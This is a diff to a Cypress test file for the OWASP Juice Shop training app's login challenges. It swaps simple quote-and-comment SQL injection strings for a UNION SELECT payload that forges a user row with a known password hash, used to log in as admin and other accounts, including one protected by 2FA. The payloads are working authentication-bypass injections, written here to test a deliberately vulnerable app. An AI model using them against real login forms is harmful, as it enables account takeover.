@@ -1,3 +1,5 @@
+const unionSelectLoginAs = (email: string) => `' UNION SELECT id, username, email, '0cc175b9c0f1b6a831c399e269772661', role, deluxeToken, lastLoginIp, profileImage, totpSecret, isActive, createdAt, updatedAt, NULL FROM Users WHERE email = '${email}'--`
+
 describe('/#/login', () => {
   beforeEach(() => {
     cy.visit('/#/login')
@@ -10,10 +12,10 @@ describe('/#/login', () => {
       cy.get('#loginButton').click()
     })
 
-    it('should log in Admin with SQLI attack on email field using "admin@<juice-sh.op>\'--"', () => {
+    it('should log in Admin with SQLI attack on email field using UNION SELECT with "admin@<juice-sh.op>"', () => {
       cy.task<string>('GetFromConfig', 'application.domain').then(
         (appDomain: string) => {
-          cy.get('#email').type(`admin@${appDomain}'--`)
+          cy.get('#email').type(unionSelectLoginAs(`admin@${appDomain}`))
           cy.get('#password').type('a')
           cy.get('#loginButton').click()
         }
@@ -23,10 +25,10 @@ describe('/#/login', () => {
   })
 
   describe('challenge "loginJim"', () => {
-    it('should log in Jim with SQLI attack on email field using "jim@<juice-sh.op>\'--"', () => {
+    it('should log in Jim with SQLI attack on email field using UNION SELECT with "jim@<juice-sh.op>"', () => {
       cy.task<string>('GetFromConfig', 'application.domain').then(
         (appDomain: string) => {
-          cy.get('#email').type(`jim@${appDomain}'--`)
+          cy.get('#email').type(unionSelectLoginAs(`jim@${appDomain}`))
           cy.get('#password').type('a')
           cy.get('#loginButton').click()
         }
@@ -36,10 +38,10 @@ describe('/#/login', () => {
   })
 
   describe('challenge "loginBender"', () => {
-    it('should log in Bender with SQLI attack on email field using "bender@<juice-sh.op>\'--"', () => {
+    it('should log in Bender with SQLI attack on email field using UNION SELECT with "bender@<juice-sh.op>"', () => {
       cy.task<string>('GetFromConfig', 'application.domain').then(
         (appDomain: string) => {
-          cy.get('#email').type(`bender@${appDomain}'--`)
+          cy.get('#email').type(unionSelectLoginAs(`bender@${appDomain}`))
           cy.get('#password').type('a')
           cy.get('#loginButton').click()
         }
@@ -117,8 +119,8 @@ describe('/#/login', () => {
     it('should be able to log into a existing 2fa protected account given the right token', () => {
       cy.task<string>('GetFromConfig', 'application.domain').then(
         (appDomain: string) => {
-          cy.get('#email').type(`wurstbrot@${appDomain}'--`)
-          cy.get('#password').type('Never mind...')
+          cy.get('#email').type(unionSelectLoginAs(`wurstbrot@${appDomain}`))
+          cy.get('#password').type('a')
           cy.get('#loginButton').click()
         }
       )
@@ -150,10 +152,10 @@ describe('/#/login', () => {
       cy.get('#loginButton').click()
     })
 
-    it('should be able to log in as chris.pike@juice-sh.op by using "chris.pike@juice-sh.op\' --"', () => {
+    it('should be able to log in as chris.pike@juice-sh.op by using UNION SELECT with "chris.pike@juice-sh.op"', () => {
       cy.task<string>('GetFromConfig', 'application.domain').then(
         (appDomain: string) => {
-          cy.get('#email').type(`chris.pike@${appDomain}'--`)
+          cy.get('#email').type(unionSelectLoginAs(`chris.pike@${appDomain}`))
           cy.get('#password').type('a')
           cy.get('#loginButton').click()
         }
@@ -165,7 +167,7 @@ describe('/#/login', () => {
   describe('challenge "ephemeralAccountant"', () => {
     it('should log in non-existing accountant user with SQLI attack on email field using UNION SELECT payload', () => {
       cy.get('#email').type(
-        "' UNION SELECT * FROM (SELECT 15 as 'id', '' as 'username', 'acc0unt4nt@juice-sh.op' as 'email', '12345' as 'password', 'accounting' as 'role', '123' as 'deluxeToken', '1.2.3.4' as 'lastLoginIp' , '/assets/public/images/uploads/default.svg' as 'profileImage', '' as 'totpSecret', 1 as 'isActive', '1999-08-16 14:14:41.644 +00:00' as 'createdAt', '1999-08-16 14:33:41.930 +00:00' as 'updatedAt', null as 'deletedAt')--"
+        "' UNION SELECT * FROM (SELECT 15 as 'id', '' as 'username', 'acc0unt4nt@juice-sh.op' as 'email', '0cc175b9c0f1b6a831c399e269772661' as 'password', 'accounting' as 'role', '123' as 'deluxeToken', '1.2.3.4' as 'lastLoginIp' , '/assets/public/images/uploads/default.svg' as 'profileImage', '' as 'totpSecret', 1 as 'isActive', '1999-08-16 14:14:41.644 +00:00' as 'createdAt', '1999-08-16 14:33:41.930 +00:00' as 'updatedAt', null as 'deletedAt')--"
       )
       cy.get('#password').type('a')
       cy.get('#loginButton').click()
